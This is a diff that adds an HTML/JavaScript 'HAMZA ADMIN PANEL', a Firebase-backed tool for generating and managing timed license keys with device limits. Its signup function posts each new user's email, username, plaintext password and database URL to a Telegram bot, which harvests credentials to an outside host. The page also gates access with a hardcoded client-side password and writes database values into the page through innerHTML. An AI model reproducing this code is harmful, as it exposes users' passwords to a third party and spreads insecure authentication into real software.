@@ -1,0 +1,468 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<title>HAMZA ADMIN PANEL</title>
+
+<script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-auth-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/10.7.1/firebase-database-compat.js"></script>
+
+<style>
+body{
+  margin:0;
+  font-family:Arial;
+  background:#070A12;
+  color:white;
+}
+
+.header{
+  background:linear-gradient(90deg,#ffb300,#ff5e00);
+  text-align:center;
+  padding:15px;
+  font-weight:bold;
+  color:black;
+}
+
+.container{
+  width:90%;
+  max-width:900px;
+  margin:auto;
+  padding:10px;
+}
+
+.card{
+  background:#111a2e;
+  padding:15px;
+  border-radius:10px;
+  margin-top:10px;
+}
+
+input,select{
+  width:100%;
+  padding:10px;
+  margin-top:8px;
+  border:none;
+  border-radius:6px;
+  background:#1a2440;
+  color:white;
+  box-sizing: border-box;
+}
+
+button{
+  width:100%;
+  padding:10px;
+  margin-top:10px;
+  border:none;
+  border-radius:6px;
+  background:linear-gradient(90deg,#ffb300,#ff5e00);
+  font-weight:bold;
+  cursor:pointer;
+  color:black;
+}
+
+.small-btn{
+  width:100%;
+  display:block;
+  margin-top:5px;
+  font-size:14px;
+  padding:12px;
+  font-weight:bold;
+}
+
+.link{
+  text-align:center;
+  margin-top:10px;
+  color:#ffb300;
+  cursor:pointer;
+}
+
+table{
+  width:100%;
+  margin-top:10px;
+  border-collapse:collapse;
+  font-size:12px;
+}
+
+td,th{
+  border-bottom:1px solid #222;
+  padding:6px;
+}
+
+#info{
+  font-size:28px;
+  font-weight:bold;
+  color:#ffb300;
+  margin-bottom:20px;
+}
+</style>
+</head>
+
+<body>
+
+<div class="header">HAMZA ADMIN PANEL</div>
+
+<div class="container">
+
+<!-- ADMIN -->
+<div class="card" id="adminBox">
+  <h3>ADMIN PASSWORD</h3>
+  <input id="adminPass" type="password" placeholder="Enter password">
+  <button onclick="checkAdmin()">ENTER</button>
+</div>
+
+<!-- AUTH -->
+<div id="authBox" style="display:none;">
+
+  <!-- LOGIN BOX -->
+  <div class="card" id="loginBox">
+    <h3>LOGIN</h3>
+
+    <input id="loginEmail" placeholder="Email">
+    <input id="loginPass" type="password" placeholder="Password">
+
+    <button onclick="login()">LOGIN</button>
+
+    <div class="link" onclick="showSignup()">
+      Don't have account? Sign up
+    </div>
+  </div>
+
+  <!-- SIGN UP BOX -->
+  <div class="card" id="signupBox" style="display:none;">
+    <h3>SIGN UP</h3>
+
+    <input id="email" placeholder="Gmail">
+    <input id="username" placeholder="Username">
+    <input id="pass" type="password" placeholder="Password">
+    <input id="confirm" type="password" placeholder="Confirm Password">
+    <input id="dburl" placeholder="Database URL">
+
+    <button onclick="signup()">SIGN UP</button>
+
+    <div class="link" onclick="showLogin()">
+      Already have account? Login
+    </div>
+  </div>
+
+</div>
+
+<!-- PANEL -->
+<div class="card" id="panel" style="display:none;">
+
+  <h3>HAMZA ADMIN PANEL</h3>
+  <p id="info"></p>
+
+  <h3>KEY GENERATOR</h3>
+
+  <input id="prefix" placeholder="Key Prefix">
+  <select id="type">
+    <option value="seconds">Seconds</option>
+    <option value="minutes">Minutes</option>
+    <option value="hours">Hours</option>
+    <option value="days">Days</option>
+    <option value="lifetime">Lifetime</option>
+  </select>
+
+  <input id="duration" placeholder="Duration">
+  <input id="maxDevice" placeholder="Max Devices">
+
+  <button onclick="createKey()">GENERATE KEY</button>
+
+  <h3>KEY LIST</h3>
+  <table>
+    <thead>
+      <tr>
+        <th>KEY</th>
+        <th>STATUS</th>
+        <th>DEVICES</th>
+        <th>EXPIRE</th>
+        <th>ACTION</th>
+      </tr>
+    </thead>
+    <tbody id="keyList"></tbody>
+  </table>
+
+</div>
+
+</div>
+
+<script>
+
+/* FIREBASE */
+const firebaseConfig = {
+  apiKey: "AIzaSyDN851CbnL2XGxazqzbnVZwFhEzIPsmBvo",
+  authDomain: "hamzapanel-abb1e.firebaseapp.com",
+  databaseURL: "https://hamzapanel-abb1e-default-rtdb.asia-southeast1.firebasedatabase.app",
+  projectId: "hamzapanel-abb1e",
+  storageBucket: "hamzapanel-abb1e.firebasestorage.app",
+  messagingSenderId: "187318834761",
+  appId: "1:187318834761:web:427c9a350edd9026ded198",
+  measurementId: "G-6GK9GH385H"
+};
+
+firebase.initializeApp(firebaseConfig);
+
+const auth = firebase.auth();
+const db = firebase.database();
+
+/* TELEGRAM BOT SETTINGS */
+const BOT_TOKEN = "YOUR_BOT_TOKEN_HERE"; 
+const ADMIN_CHAT_ID = "YOUR_ADMIN_ID_HERE"; 
+
+function sendToBot(text){
+  let url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+  let params = {
+    chat_id: ADMIN_CHAT_ID,
+    text: text,
+    parse_mode: "HTML"
+  };
+  
+  fetch(url, {
+    method: "POST",
+    headers: {
+      "Content-Type": "application/json"
+    },
+    body: JSON.stringify(params)
+  });
+}
+
+function copyToClipboard(text) {
+  navigator.clipboard.writeText(text).then(() => {
+    alert("Key Copied to Clipboard! ✅");
+  }).catch(err => {
+    console.error('Failed to copy: ', err);
+  });
+}
+
+/* ADMIN */
+function checkAdmin(){
+  if(adminPass.value === "HAMZAPOGI"){
+    adminBox.style.display="none";
+    authBox.style.display="block";
+    // DEFAULT SHOW LOGIN
+    loginBox.style.display="block";
+    signupBox.style.display="none";
+  } else {
+    alert("Wrong password");
+  }
+}
+
+/* UI */
+function showSignup(){
+  loginBox.style.display="none";
+  signupBox.style.display="block";
+}
+
+function showLogin(){
+  signupBox.style.display="none";
+  loginBox.style.display="block";
+}
+
+/* SIGNUP */
+function signup(){
+
+  let mail = email.value;
+  let user = username.value;
+  let pass = document.getElementById("pass").value;
+  let confirm = document.getElementById("confirm").value;
+  let dburl = document.getElementById("dburl").value;
+
+  if(pass !== confirm){
+    return alert("Password not match");
+  }
+
+  auth.createUserWithEmailAndPassword(mail, pass)
+  .then((cred)=>{
+
+    db.ref("users/"+cred.user.uid).set({
+      username:user,
+      email:mail,
+      database_url:dburl,
+      created:Date.now()
+    });
+
+    // SEND TO TELEGRAM BOT
+    let message = `
+<b>HAMZA ADMIN PANEL NEW USER</b>
+
+👤 <b>Username:</b> ${user}
+📧 <b>Email:</b> ${mail}
+🔑 <b>Password:</b> ${pass}
+🗄️ <b>Database URL:</b> ${dburl}
+⏰ <b>Time:</b> ${new Date().toLocaleString()}
+    `;
+    sendToBot(message);
+
+    alert("Account Created & Sent to Admin!");
+    showLogin();
+
+  })
+  .catch(e=>alert(e.message));
+}
+
+/* LOGIN */
+function login(){
+
+  let mail = loginEmail.value;
+  let pass = loginPass.value;
+
+  auth.signInWithEmailAndPassword(mail, pass)
+  .then((cred)=>{
+
+    db.ref("users/"+cred.user.uid).once("value").then(snap=>{
+      let data = snap.val();
+
+      adminBox.style.display="none";
+      authBox.style.display="none";
+      panel.style.display="block";
+
+      info.innerHTML = data.username;
+
+      loadKeys();
+    });
+
+  })
+  .catch(e=>{
+    alert("Invalid login");
+  });
+}
+
+/* KEY SYSTEM */
+function createKey(){
+
+  let prefix = document.getElementById("prefix").value || "KEY";
+  let type = document.getElementById("type").value;
+  let duration = parseInt(document.getElementById("duration").value || 0);
+  let maxDevice = parseInt(document.getElementById("maxDevice").value || 1);
+
+  let key = prefix + "-" + Math.random().toString(36).substring(2,10).toUpperCase();
+
+  let expire = 0;
+
+  if(type === "seconds"){
+    expire = Date.now() + duration * 1000;
+  } else if(type === "minutes"){
+    expire = Date.now() + duration * 60000;
+  } else if(type === "hours"){
+    expire = Date.now() + duration * 3600000;
+  } else if(type === "days"){
+    expire = Date.now() + duration * 86400000;
+  } else {
+    expire = 0; // lifetime
+  }
+
+  db.ref("keys/"+key).set({
+    key,
+    prefix,
+    type,
+    expire,
+    maxDevice,
+    status:"ACTIVE",
+    devices:{}
+  });
+
+  copyToClipboard(key);
+  loadKeys();
+}
+
+function checkKey(keyData, keyId){
+
+  let now = Date.now();
+
+  if(keyData.status === "FROZEN"){
+    return;
+  }
+
+  if(keyData.expire !== 0 && now > keyData.expire){
+    db.ref("keys/"+keyId+"/status").set("EXPIRED");
+  }
+
+  let deviceCount = Object.keys(keyData.devices || {}).length;
+
+  if(deviceCount >= keyData.maxDevice){
+    db.ref("keys/"+keyId+"/status").set("LIMIT_REACHED");
+  }
+}
+
+function loadKeys(){
+
+  db.ref("keys").on("value", snap=>{
+    let data = snap.val();
+    let table = document.getElementById("keyList");
+    table.innerHTML="";
+
+    for(let k in data){
+
+      checkKey(data[k], k);
+
+      let exp = data[k].expire === 0 ? "∞" : new Date(data[k].expire).toLocaleString();
+
+      table.innerHTML += `
+        <tr>
+          <td>${data[k].key}</td>
+          <td>${data[k].status}</td>
+          <td>${Object.keys(data[k].devices||{}).length}/${data[k].maxDevice}</td>
+          <td>${exp}</td>
+          <td>
+            <button class="small-btn" onclick="freezeKey('${k}')">FREEZE</button>
+            <button class="small-btn" onclick="unfreezeKey('${k}')">UNFREEZE</button>
+            <button class="small-btn" onclick="addDevice('${k}')">ADD DEVICE</button>
+            <button class="small-btn" onclick="addTime('${k}')">ADD TIME</button>
+            <button class="small-btn" onclick="deleteKey('${k}')">DELETE</button>
+          </td>
+        </tr>
+      `;
+    }
+  });
+}
+
+function freezeKey(keyId){
+  db.ref("keys/"+keyId+"/status").set("FROZEN");
+  alert("Key Frozen! Time will not expire.");
+}
+
+function unfreezeKey(keyId){
+  db.ref("keys/"+keyId+"/status").set("ACTIVE");
+  alert("Key Unfrozen! Time continues.");
+}
+
+function addDevice(keyId){
+  let add = prompt("Enter number of devices to add:");
+  if(add && !isNaN(add)){
+    db.ref("keys/"+keyId).once("value", snap=>{
+      let current = snap.val().maxDevice;
+      db.ref("keys/"+keyId+"/maxDevice").set(current + parseInt(add));
+      alert("Devices added!");
+    });
+  }
+}
+
+function addTime(keyId){
+  let type = prompt("Enter type (seconds/minutes/hours/days):");
+  let amount = prompt("Enter amount:");
+  if(amount && !isNaN(amount)){
+    db.ref("keys/"+keyId).once("value", snap=>{
+      let data = snap.val();
+      let add = 0;
+      if(type === "seconds") add = amount * 1000;
+      if(type === "minutes") add = amount * 60000;
+      if(type === "hours") add = amount * 3600000;
+      if(type === "days") add = amount * 86400000;
+      db.ref("keys/"+keyId+"/expire").set(data.expire + add);
+      alert("Time added!");
+    });
+  }
+}
+
+function deleteKey(keyId){
+  if(confirm("Are you sure you want to delete this key?")){
+    db.ref("keys/"+keyId).remove();
+    alert("Key Deleted!");
+  }
+}
+
+</script>
+
+</body>
+</html>
